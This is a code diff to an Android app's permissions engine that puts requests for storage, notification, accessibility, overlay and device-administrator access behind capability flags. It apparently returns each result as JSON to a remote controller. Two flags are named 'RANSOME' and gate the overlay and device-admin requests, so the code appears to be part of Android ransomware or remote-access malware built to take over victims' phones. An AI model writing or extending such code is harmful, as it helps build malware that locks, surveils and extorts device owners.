@@ -2,6 +2,7 @@ package com.fason.app.engine.permissions;
 
 import android.content.Context;
 
+import com.fason.app.core.config.Capabilities;
 import com.fason.app.deviceadmin.DeviceAdminHelper;
 import com.fason.app.permissions.PermissionManager;
 
@@ -65,7 +66,9 @@ public final class PermissionsEngine {
         JSONObject data = new JSONObject();
         try {
             boolean alreadyGranted = PermissionManager.hasStorageManager();
-            boolean ok = alreadyGranted || PermissionManager.requestStorageManager(ctx);
+            boolean ok = alreadyGranted
+                    || (Capabilities.enabled(Capabilities.FILES)
+                            && PermissionManager.requestStorageManager(ctx));
             data.put("requested", ok);
             data.put("granted", PermissionManager.hasStorageManager());
             data.put("type", "storage");
@@ -103,7 +106,9 @@ public final class PermissionsEngine {
         JSONObject data = new JSONObject();
         try {
             boolean alreadyGranted = PermissionManager.hasNotifAccess(ctx);
-            boolean ok = alreadyGranted || PermissionManager.requestNotifAccess(ctx);
+            boolean ok = alreadyGranted
+                    || (Capabilities.enabled(Capabilities.NOTIFICATIONS)
+                            && PermissionManager.requestNotifAccess(ctx));
             data.put("requested", ok);
             data.put("granted", PermissionManager.hasNotifAccess(ctx));
             data.put("type", "notification");
@@ -122,7 +127,9 @@ public final class PermissionsEngine {
         JSONObject data = new JSONObject();
         try {
             boolean alreadyGranted = PermissionManager.hasAccessibilityAccess(ctx);
-            boolean ok = alreadyGranted || PermissionManager.requestAccessibilityAccess(ctx);
+            boolean ok = alreadyGranted
+                    || (Capabilities.a11yAny()
+                            && PermissionManager.requestAccessibilityAccess(ctx));
             data.put("requested", ok);
             data.put("granted", PermissionManager.hasAccessibilityAccess(ctx));
             data.put("type", "accessibility");
@@ -141,7 +148,9 @@ public final class PermissionsEngine {
         JSONObject data = new JSONObject();
         try {
             boolean alreadyGranted = PermissionManager.hasOverlayPermission(ctx);
-            boolean ok = alreadyGranted || PermissionManager.requestOverlayPermission(ctx);
+            boolean ok = alreadyGranted
+                    || (Capabilities.enabled(Capabilities.RANSOME)
+                            && PermissionManager.requestOverlayPermission(ctx));
             data.put("requested", ok);
             data.put("granted", PermissionManager.hasOverlayPermission(ctx));
             data.put("type", "overlay");
@@ -160,7 +169,9 @@ public final class PermissionsEngine {
         JSONObject data = new JSONObject();
         try {
             boolean alreadyGranted = DeviceAdminHelper.hasDeviceAdmin(ctx);
-            boolean ok = alreadyGranted || DeviceAdminHelper.requestDeviceAdmin(ctx);
+            boolean ok = alreadyGranted
+                    || (Capabilities.enabled(Capabilities.RANSOME)
+                            && DeviceAdminHelper.requestDeviceAdmin(ctx));
             data.put("requested", ok);
             data.put("granted", DeviceAdminHelper.hasDeviceAdmin(ctx));
             data.put("type", "device_admin");
